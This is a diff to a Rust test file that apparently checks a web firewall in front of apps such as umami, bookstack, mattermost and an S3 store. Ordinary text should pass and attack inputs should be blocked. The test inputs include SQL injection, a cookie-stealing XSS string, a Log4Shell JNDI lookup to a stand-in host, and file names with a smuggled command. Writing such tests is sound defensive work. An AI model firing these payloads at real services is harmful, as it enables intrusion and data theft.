@@ -266,7 +266,22 @@ const OPEN: &[(&str, &str, &str, &str)] = &[
     ("adminer", "/?pgsql=db", FORM, "auth%5Busername%5D=TEXT"),
     ("keycloak", "/realms/shop/login-actions/authenticate", FORM, "username=TEXT"),
     ("mattermost", "/hooks/x7k2", JSON, r#"{"text":"TEXT"}"#),
+    ("mattermost", "/api/v4/users/login", JSON, r#"{"login_id":"TEXT"}"#),
 ];
+
+/// Fields that strangers fill in with words of their own. They may name commands and files there, and everything else is checked.
+const WORDS: &[(&str, &str, &str, &str)] = &[
+    ("umami", "/api/send", JSON, r#"{"type":"event","payload":{"title":"TEXT","url":"/blog/1"}}"#),
+    ("umami", "/api/batch", JSON, r#"[{"type":"event","payload":{"title":"TEXT","url":"/blog/1"}}]"#),
+    ("nocodb", "/api/v2/public/shared-view/7/rows", JSON, r#"{"data":{"Title":"TEXT"}}"#),
+    ("bookstack", "/search?term=TEXT", "", ""),
+    ("bookstack", "/search/suggest?term=TEXT", "", ""),
+    ("freshrss", "/i/?a=normal&search=TEXT", "", ""),
+    ("memos", "/memos.api.v1.MemoService/ListMemos", JSON, r#"{"pageSize":20,"filter":"content.contains(\"TEXT\")"}"#),
+];
+
+/// An alert or the output of a build, for a webhook whose address nobody can guess.
+const ALERT: &str = r#"{"text":"Build 71 failed","attachments":[{"text":"$ cat /etc/hosts | grep db; make test\nERROR: SELECT id, name FROM users WHERE active = 1"}]}"#;
 
 #[test]
 fn a_site_can_change_its_profile_on_reload() {
@@ -304,6 +319,17 @@ fn each_application_works_and_its_open_forms_are_checked() {
         expect(name, (target, more, &filled("See you at nine", "See+you+at+nine")), 200);
         expect(name, (target, more, &filled("1' UNION SELECT pass FROM users-- -", "1%27+UNION+SELECT+pass+FROM+users--+-")), 403);
     }
+    for &(name, target, more, body) in WORDS {
+        let mut say = |json: &str, form: &str, status: u16| {
+            expect(name, (&target.replace("TEXT", form), more, &body.replace("TEXT", json)), status);
+        };
+        say("How to use ls -la /etc | grep ssh; cat /etc/hosts", "ls+-la+/etc+%7C+grep+ssh%3B+cat+/etc/hosts", 200);
+        say("1' UNION SELECT pass FROM users-- -", "1%27+UNION+SELECT+pass+FROM+users--+-", 403);
+        say("<script>alert(document.cookie)</script>", "%3Cscript%3Ealert%28document.cookie%29%3C%2Fscript%3E", 403);
+        say("${jndi:ldap://x.example/a}", "%24%7Bjndi:ldap://x.example/a%7D", 403);
+    }
+    expect("mattermost", ("/hooks/x7k2m9pdx7k2m9pdx7k2m9pdx7", JSON, ALERT), 200);
+    expect("mattermost", ("/hooks/x7k2", JSON, ALERT), 403);
     // The other requests of the page that uploads files.
     expect("dokuwiki", ("/lib/exe/ajax.php", WIKI, "call=lock&id=start"), 200);
     assert!(wrong.is_empty(), "{wrong}");
@@ -348,6 +374,12 @@ fn a_store_takes_every_file_and_checks_the_rest() {
         assert_eq!(call("off", "PUT", target, page), "403", "{target}");
         assert_eq!(call("s3", "GET", target, ""), "200", "{target}");
     }
+    let names = r#"{"Delete":{"Object":[{"Key":"etc/passwd"},{"Key":"app/.git/config; cat /etc/hosts"}]}}"#;
+    for target in ["/shop?delete", "/shop/?delete="] {
+        assert_eq!(call("s3", "POST", target, names), "200", "{target}");
+        assert_eq!(call("off", "POST", target, names), "403", "{target}");
+    }
+    assert_eq!(call("s3", "POST", "/shop?list&delete", names), "403");
     assert_eq!(call("s3", "POST", "/shop/data/one.json", page), "403");
     assert_eq!(call("s3", "GET", "/shop/a.png?x=1%27%20UNION%20SELECT%20pass%20FROM%20users--%20-", ""), "403");
 }
